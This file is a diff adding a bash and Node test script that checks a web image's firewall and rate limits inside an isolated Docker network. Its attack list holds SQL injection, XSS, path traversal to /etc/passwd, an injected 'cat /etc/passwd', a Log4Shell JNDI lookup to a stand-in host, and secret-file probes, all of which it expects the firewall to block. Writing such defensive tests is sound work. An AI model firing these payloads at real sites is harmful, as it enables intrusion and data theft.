@@ -1,0 +1,92 @@
+#!/bin/bash
+# Checks the firewall and the rate limits of a web image, in a network of its own with no way out, against a
+# stand-in for the API. Usage: check-waf.sh <web image>
+set -euo pipefail
+image=${1:?Usage: check-waf.sh <web image>}
+net=onl-waf-$$
+docker network create --internal "$net" >/dev/null
+trap 'docker rm -fv "$net-web" "$net-api" >/dev/null 2>&1 || true; docker network rm "$net" >/dev/null' EXIT
+docker run -d --network "$net" --name "$net-api" --network-alias api node:22-alpine node -e '
+require("http").createServer((q,r)=>{
+  let size=0; q.on("data",(d)=>size+=d.length).on("end",()=>{
+    if(q.url.startsWith("/api/v1/ai/chat")){ r.writeHead(200,{"content-type":"text/event-stream","x-accel-buffering":"no"}); let n=0; const t=setInterval(()=>{r.write("data: {\"t\":\"x\"}\n\n"); if(++n===4){clearInterval(t);r.end()}},250); return }
+    r.writeHead(200,{"content-type":"application/json"}); r.end(JSON.stringify({size,method:q.method,ip:q.headers["x-forwarded-for"]}))
+  })
+}).listen(5080)' >/dev/null
+docker run -d --network "$net" --name "$net-web" --network-alias web "$image" >/dev/null
+for i in $(seq 1 30); do docker exec "$net-web" wget -q -O /dev/null http://127.0.0.1/ 2>/dev/null && break; sleep 1; done
+docker exec "$net-web" nginx -t 2>&1 | tail -1
+docker run --rm -i --network "$net" node:22-alpine node --input-type=module <<'NODE'
+import assert from 'node:assert/strict';
+let last = 9;
+const from = () => `203.0.113.${++last % 250}`;
+// Host names the site, as the proxy in front does: fetch cannot set it, a plain request can.
+import http from 'node:http';
+const ask = (path, { method = 'GET', headers = {}, body, ip = from() } = {}) => new Promise((ok, bad) => {
+  const q = http.request({ host: 'web', path, method, headers: { host: 'onenetlab.com', 'user-agent': 'Mozilla/5.0', accept: '*/*', 'x-forwarded-for': ip, ...headers, ...(body ? { 'content-length': Buffer.byteLength(body) } : {}) } }, (r) => {
+    const parts = []; r.on('data', (d) => parts.push([Date.now(), d])).on('end', () => ok({ status: r.statusCode, headers: r.headers, text: Buffer.concat(parts.map((p) => p[1])).toString(), parts }));
+  }).on('error', bad);
+  q.end(body);
+});
+const json = (path, value, more = {}) => ask(path, { method: 'POST', body: JSON.stringify(value), ...more, headers: { 'content-type': 'application/json', ...more.headers } });
+
+// Attacks are refused.
+const attacks = [
+  "/api/v1/labs?q=1'%20OR%20'1'='1'%20--%20", '/api/v1/labs?id=1%20UNION%20SELECT%20username,password%20FROM%20users--',
+  '/labs?q=%3Cscript%3Ealert(document.cookie)%3C/script%3E', '/?x=%3Cimg%20src=x%20onerror=alert(1)%3E',
+  '/api/v1/textbooks/..%2f..%2f..%2fetc%2fpasswd', '/?file=../../../../etc/passwd', '/?cmd=;cat%20/etc/passwd', '/?u=$%7Bjndi:ldap://evil.test/a%7D',
+  '/.env', '/.git/config',
+];
+for (const path of attacks) assert.equal((await ask(path)).status, 403, path);
+assert.equal((await ask('/', { headers: { 'user-agent': 'sqlmap/1.8' } })).status, 403, 'scanner');
+assert.equal((await json('/api/v1/auth/login', { email: "a' OR 1=1 UNION SELECT * FROM users --", password: 'x' })).status, 403, 'SQL in a sign-in form');
+console.log(`${attacks.length + 2} attacks refused.`);
+
+// Lessons are full of things that look like attacks. They pass.
+const ios = "conf t\nip access-list extended WEB\n permit tcp any host 10.0.0.1 eq www\nend\ncopy running-config tftp://10.0.0.9/../r1.cfg";
+const nasty = `<script>alert(1)</script>\n<?php system($_GET['c']); ?>\nSELECT * FROM users WHERE id=1 OR 1=1; cat /etc/passwd | sh\n${ios}`;
+const fine = [
+  ['question to Nori', () => json('/api/v1/ai/chat', { question: nasty, context: nasty }, { headers: { authorization: "Bearer SECRET-TOKEN' OR 1=1 --", 'x-llm-api-key': "SECRET-APIKEY' UNION SELECT 1 --" } })],
+  ['lab of 16 MB', () => json('/api/v1/my-labs', { data: nasty.repeat(Math.ceil(16e6 / nasty.length)) })],
+  ['PUT', () => json('/api/v1/my-labs/1', { data: nasty }, { method: 'PUT' })],
+  ['DELETE', () => ask('/api/v1/my-labs/1', { method: 'DELETE' })],
+  ['a strong password', () => json('/api/v1/auth/login', { email: 'an.nguyen@example.com', password: "SECRET-PASSWORD' OR 1=1; <script>" })],
+  ['a name with accents', () => json('/api/v1/auth/register', { email: 'b@example.com', password: 'Abcd1234!', displayName: "Nguyễn Văn O'Brien", acceptTerms: true })],
+  ['return from Google', () => ask('/api/v1/auth/google/callback?state=abc.def-ghi&code=4%2F0SECRETCODE_x&scope=email+profile+openid+https%3A%2F%2Fwww.googleapis.com%2Fauth%2Fuserinfo.email+https%3A%2F%2Fwww.googleapis.com%2Fauth%2Fuserinfo.profile&authuser=0&prompt=consent&hd=onenetlab.com')],
+  ['start of Google sign-in', () => ask('/api/v1/auth/google/start?returnTo=%23%2Flabs%2Fospf-single-area%3Ftab%3D1')],
+  ['a page of the book', () => ask('/api/v1/textbooks/ONL-1-01-en.pdf', { headers: { range: 'bytes=0-65535' } })],
+  ['home', () => ask('/')], ['a lab page', () => ask('/en/labs/router-basics')], ['sitemap', () => ask('/sitemap.xml')],
+  ['search from Google', () => ask('/labs?utm_source=google&gclid=EAIaIQobChMI-x_y', { headers: { referer: 'https://www.google.com/' } })],
+];
+for (const [name, run] of fine) { const r = await run(); assert.equal(r.status, 200, `${name}: ${r.status}`); }
+const big = JSON.parse((await json('/api/v1/my-labs', { data: 'x'.repeat(16e6) })).text); assert.ok(big.size > 16e6);
+console.log(`${fine.length + 1} ordinary requests passed.`);
+
+const stream = await json('/api/v1/ai/chat', { question: 'x' });
+assert.ok(stream.parts.length >= 3 && stream.parts.at(-1)[0] - stream.parts[0][0] > 400, 'the answer has to arrive in pieces');
+assert.equal(JSON.parse((await ask('/api/v1/health', { ip: '198.51.100.20' })).text).ip, '198.51.100.20');
+// Whoever forges the header only adds a name in front; the last one is written by our own proxy.
+assert.equal(JSON.parse((await ask('/api/v1/health', { ip: '1.2.3.4, 198.51.100.20' })).text).ip, '198.51.100.20');
+console.log('Answers stream, and the API sees the address of the visitor.');
+
+// One address floods the API; another one works as if nothing happened.
+const count = (all) => all.reduce((n, r) => ({ ...n, [r.status]: (n[r.status] ?? 0) + 1 }), {});
+const [flood, other] = await Promise.all([
+  Promise.all(Array.from({ length: 1000 }, () => ask('/api/v1/health', { ip: '198.51.100.66' }).catch(() => ({ status: 'closed' })))),
+  (async () => { const all = []; for (let i = 0; i < 20; i++) { all.push(await ask('/api/v1/health', { ip: '198.51.100.77' })); await new Promise((r) => setTimeout(r, 40)); } return all; })(),
+]);
+console.log('1000 requests from one address:', count(flood), '- another address meanwhile:', count(other));
+assert.ok((count(flood)[429] ?? 0) > 700); assert.deepEqual(count(other), { 200: 20 });
+const logins = count(await Promise.all(Array.from({ length: 90 }, () => json('/api/v1/auth/login', { email: 'a@b.co', password: 'x' }, { ip: '198.51.100.88' }))));
+console.log('90 sign-ins from one address:', logins); assert.ok(logins[429] >= 40);
+// Opening the site loads about a hundred files at once, and a class opens it together.
+const class40 = count(await Promise.all(Array.from({ length: 90 }, () => ask('/nori.svg', { ip: '198.51.100.99' }))));
+assert.deepEqual(class40, { 200: 90 });
+// The proxy did not name the visitor: no shared limit for everybody.
+const unknown = count(await Promise.all(Array.from({ length: 90 }, () => json('/api/v1/auth/login', { email: 'a@b.co', password: 'x' }, { ip: '172.20.0.1' }))));
+assert.deepEqual(unknown, { 200: 90 });
+NODE
+log=$(docker logs "$net-web" 2>&1)
+grep -c '"ruleId"' <<<"$log" | sed 's/^/Log entries with a rule: /'
+if grep -qE 'SECRET-?(TOKEN|APIKEY|PASSWORD|CODE)' <<<"$log"; then echo 'A secret is in the log of the web container.' >&2; grep -oE '.{60}SECRET-?(TOKEN|APIKEY|PASSWORD|CODE)' <<<"$log" | head -5 >&2; exit 1; fi
+echo 'No password, key or sign-in code in the log.'
